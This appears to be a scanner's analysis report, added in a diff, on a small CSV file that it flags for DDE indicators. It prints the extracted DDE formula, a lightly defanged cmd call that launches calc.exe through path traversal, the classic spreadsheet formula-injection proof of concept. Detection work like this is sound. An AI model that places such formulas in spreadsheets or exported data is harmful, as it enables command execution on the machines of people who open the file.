@@ -1,0 +1,29 @@
+Document
+  file: f8043ca569fd67ea76bf06b07567c4f6b4534e548689d40f6c80ddad4ba7fd92.csv
+  size: 50 bytes
+  container: text/CSV-like document
+  format: CSV-like text
+  office family: unknown
+  encrypted: no
+
+Features
+  VBA project: no
+  XLM macros: unknown
+  DDE indicators: yes
+  exploit indicators: no
+  embedded objects: 0
+  external relationships: 0
+
+Inherited features
+  VBA project: no
+  XLM macros: unknown
+  DDE indicators: yes
+  exploit indicators: no
+  embedded objects: 0
+  external relationships: 0
+
+DDE
+  - formula at row[0]/cell[0] (csv) expression==cm[d]|'/k \..\..\..\Windows\System32\calc[.]exe'!A0 application=cm[d] topic=/k \..\..\..\Windows\System32\calc[.]exe item=A0
+
+Hints
+  - Dynamic document surfaces found; run `docu-emul <file>` for a unified behavior trace
